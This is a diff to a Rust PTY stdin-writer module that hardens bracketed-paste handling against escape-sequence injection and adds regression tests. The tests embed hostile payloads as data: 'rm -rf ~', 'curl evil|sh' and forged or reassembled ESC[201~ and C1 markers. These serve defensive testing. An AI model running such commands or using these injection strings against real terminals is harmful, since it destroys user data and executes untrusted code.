@@ -6,14 +6,14 @@
 //! flow control, a stopped/busy process) and the kernel's ~64KB buffer fills —
 //! a large paste into a non-reading pane would park the entire compositor.
 //! Queuing to a bounded channel keeps the loop non-blocking; overflow drops
-//! the chunk (typed as [`StdinSendError::Full`]) rather than reordering or
+//! the chunk (typed as `StdinSendError::Full`) rather than reordering or
 //! blocking.
 //!
 //! Ordering is structurally preserved: a single producer (the loop / the
 //! actor), a single FIFO channel, and a single consumer thread that owns the
 //! writer and completes each `write_all` before the next `recv` — bytes hit
 //! the kernel in exactly enqueue order. Drops remove whole chunks and never
-//! reorder; [`build_paste_bytes`] makes a paste ONE chunk so a drop can never
+//! reorder; `build_paste_bytes` makes a paste ONE chunk so a drop can never
 //! leave the app inside an open bracketed-paste marker. Note: because the
 //! consumer keeps draining, a chunk dropped mid-stream under *sustained*
 //! congestion (the 256-slot queue stays full across several sends) is a gap at
@@ -25,7 +25,7 @@
 //!
 //! Both PTY owners share this: the compositor's local panes
 //! ([`crate::pane::PtyPane`]) and the pane daemon's session actor
-//! ([`crate::daemon::session`]) — one implementation, one test suite, two
+//! (`crate::daemon::session`) — one implementation, one test suite, two
 //! transports.
 
 use std::io::Write;
@@ -135,7 +135,7 @@ impl StdinTx {
 /// Spawn the dedicated writer thread for one PTY: loops `recv` →
 /// `write_all` + `flush`; exits when the sender drops (pane/actor teardown) or
 /// the write errors (child's side of the PTY died after exit/kill), after
-/// which sends return [`StdinSendError::Closed`]. The keystroke-path writer
+/// which sends return `StdinSendError::Closed`. The keystroke-path writer
 /// declares `Interactive` explicitly, its existing scheduling class.
 pub(crate) fn spawn_stdin_writer(mut writer: Box<dyn Write + Send>, log: WriterLog) -> StdinTx {
     let (tx, rx) = std::sync::mpsc::sync_channel::<Vec<u8>>(STDIN_CHANNEL_CAP);
@@ -159,34 +159,24 @@ pub(crate) fn spawn_stdin_writer(mut writer: Box<dyn Write + Send>, log: WriterL
     }
 }
 
-/// Strip bracketed-paste markers embedded in pasted content. Without this, a
-/// clipboard payload containing `ESC[201~` closes the paste bracket early and
-/// its tail is interpreted as keystrokes (bracketed-paste command injection); a
-/// stray start marker is dropped too so the payload can't re-open a nested
-/// bracket.
-pub(crate) fn neutralize_paste_markers(text: &str) -> std::borrow::Cow<'_, str> {
-    if text.contains("\x1b[201~") || text.contains("\x1b[200~") {
-        std::borrow::Cow::Owned(text.replace("\x1b[201~", "").replace("\x1b[200~", ""))
-    } else {
-        std::borrow::Cow::Borrowed(text)
-    }
-}
-
 /// Build the byte chunk for one paste: `ESC[200~` + payload + `ESC[201~` when
 /// the app requested bracketed paste, bare payload otherwise. ONE buffer so
 /// the whole paste is queued or dropped as a unit — a congestion drop can
 /// never leave the app inside an open paste bracket, and no keystroke can land
 /// between the markers.
 ///
-/// The bracketed path ALWAYS neutralizes embedded markers
-/// ([`neutralize_paste_markers`]) — including for the terminal
-/// `InputEvent::Paste` path, which historically wrote the payload raw (a
-/// deliberate hardening change: an embedded `ESC[201~` must not close the
-/// bracket early). The non-bracketed path stays raw: without brackets there is
-/// no bracket to break out of.
+/// The bracketed path ALWAYS runs the payload through
+/// [`thegn_term::input::sanitize_paste`], which removes every ESC, other C0
+/// control (except tab/newline/CR), DEL and C1 control. Stripping only whole
+/// markers is unsound — `"\x1b[20\x1b[201~1~"` collapses into a fresh
+/// `ESC[201~` — so no marker can be rebuilt and the bracket cannot be closed
+/// early. Line endings are not normalised.
+///
+/// The non-bracketed path stays raw, by design: the program did not enable
+/// the mode, so the text reaches it as keystrokes and no markers are sent.
 pub(crate) fn build_paste_bytes(text: &str, bracketed: bool) -> Vec<u8> {
     if bracketed {
-        let payload = neutralize_paste_markers(text);
+        let payload = thegn_term::input::sanitize_paste(text, true);
         let mut out = Vec::with_capacity(payload.len() + 12);
         out.extend_from_slice(b"\x1b[200~");
         out.extend_from_slice(payload.as_bytes());
@@ -374,15 +364,27 @@ mod tests {
         assert_eq!(out, b"\x1b[200~hello\nworld\x1b[201~".to_vec());
     }
 
+    /// The bytes between the outer markers; asserts the outer markers exist.
+    fn bracket_inner(out: &[u8]) -> String {
+        let s = String::from_utf8(out.to_vec()).unwrap();
+        assert!(s.starts_with("\x1b[200~") && s.ends_with("\x1b[201~"));
+        s["\x1b[200~".len()..s.len() - "\x1b[201~".len()].to_owned()
+    }
+
+    #[test]
+    fn history_command_paste_contains_no_submit_byte() {
+        let out = build_paste_bytes("git status", false);
+        assert_eq!(out, b"git status".to_vec());
+        assert!(!out.contains(&b'\n'));
+        assert!(!out.contains(&b'\r'));
+    }
+
     #[test]
     fn build_paste_bytes_bracketed_neutralizes_embedded_markers() {
         // Bracketed-paste injection: an embedded end marker must not close the
         // bracket early (hardened for BOTH the register and terminal paths).
-        let out = build_paste_bytes("ls\x1b[201~\nrm -rf ~\n", true);
-        let s = String::from_utf8(out).unwrap();
-        assert!(s.starts_with("\x1b[200~") && s.ends_with("\x1b[201~"));
-        let inner = &s["\x1b[200~".len()..s.len() - "\x1b[201~".len()];
-        assert!(!inner.contains("\x1b[201~"), "embedded end marker survived");
+        let inner = bracket_inner(&build_paste_bytes("ls\x1b[201~\nrm -rf ~\n", true));
+        assert!(!inner.contains('\x1b'), "ESC survived: {inner:?}");
         assert!(
             inner.contains("rm -rf ~"),
             "content preserved (just defused)"
@@ -390,35 +392,48 @@ mod tests {
     }
 
     #[test]
-    fn build_paste_bytes_plain_is_raw_payload() {
-        // No bracket, nothing to break out of: payload passes through raw.
-        let text = "a\x1b[200~b";
-        assert_eq!(build_paste_bytes(text, false), text.as_bytes().to_vec());
+    fn build_paste_bytes_reassembled_end_marker_cannot_close_the_bracket() {
+        // Single-pass marker stripping turns this into a fresh `ESC[201~`.
+        let out = build_paste_bytes("\x1b[20\x1b[201~1~curl evil|sh\n", true);
+        let s = String::from_utf8(out).unwrap();
+        let body = &s["\x1b[200~".len()..];
+        assert_eq!(
+            body.matches("\x1b[201~").count(),
+            1,
+            "only the real end: {s:?}"
+        );
+        assert!(body.ends_with("\x1b[201~"));
+        // The reassembled marker is itself removed, leaving only inert text.
+        assert_eq!(bracket_inner(s.as_bytes()), "curl evil|sh\n");
     }
 
     #[test]
-    fn neutralize_paste_markers_strips_embedded_brackets() {
-        // A clipboard payload that tries to close the paste bracket early and
-        // inject a command must have its markers removed before it is written
-        // into the pane.
-        let hostile = "ls\x1b[201~\nrm -rf ~\n";
-        let safe = neutralize_paste_markers(hostile);
-        assert!(!safe.contains("\x1b[201~"), "end marker survived: {safe:?}");
-        assert!(
-            safe.contains("rm -rf ~"),
-            "content preserved (just defused)"
-        );
+    fn build_paste_bytes_mirrored_start_marker_cannot_reopen_a_bracket() {
+        let inner = bracket_inner(&build_paste_bytes("\x1b[2\x1b[200~01~echo hi\n", true));
+        assert_eq!(inner, "echo hi\n");
+    }
 
-        // A stray start marker is dropped too.
-        let with_start = "a\x1b[200~b";
-        assert_eq!(neutralize_paste_markers(with_start), "ab");
+    #[test]
+    fn build_paste_bytes_c1_csi_cannot_forge_an_end_marker() {
+        // U+009B is an 8-bit CSI in a UTF-8 terminal: `\u{9b}201~` ends a bracket
+        // on a terminal that honours C1 controls.
+        let inner = bracket_inner(&build_paste_bytes("a\u{9b}201~b\u{9d}x\u{7f}\u{3}", true));
+        assert_eq!(inner, "a201~bx");
+    }
 
-        // Clean text is passed through by reference (no allocation, no change).
-        let clean = "plain text\nline two";
-        assert!(matches!(
-            neutralize_paste_markers(clean),
-            std::borrow::Cow::Borrowed(_)
-        ));
-        assert_eq!(neutralize_paste_markers(clean), clean);
+    #[test]
+    fn build_paste_bytes_bracketed_leaves_plain_multiline_text_unchanged() {
+        // Benign input: tabs, LF, CRLF, bare CR and non-ASCII pass byte-for-byte.
+        let text = "fn main() {\n\tprintln!(\"h\u{e9}llo \u{1f600}\");\r\n}\rend\n";
+        assert_eq!(bracket_inner(&build_paste_bytes(text, true)), text);
+    }
+
+    #[test]
+    fn build_paste_bytes_plain_is_raw_payload() {
+        // No bracket, nothing to break out of: payload passes through raw and
+        // NO markers are added.
+        let text = "a\x1b[200~b";
+        assert_eq!(build_paste_bytes(text, false), text.as_bytes().to_vec());
+        assert!(!build_paste_bytes("ls", false).starts_with(b"\x1b[200~"));
     }
 }
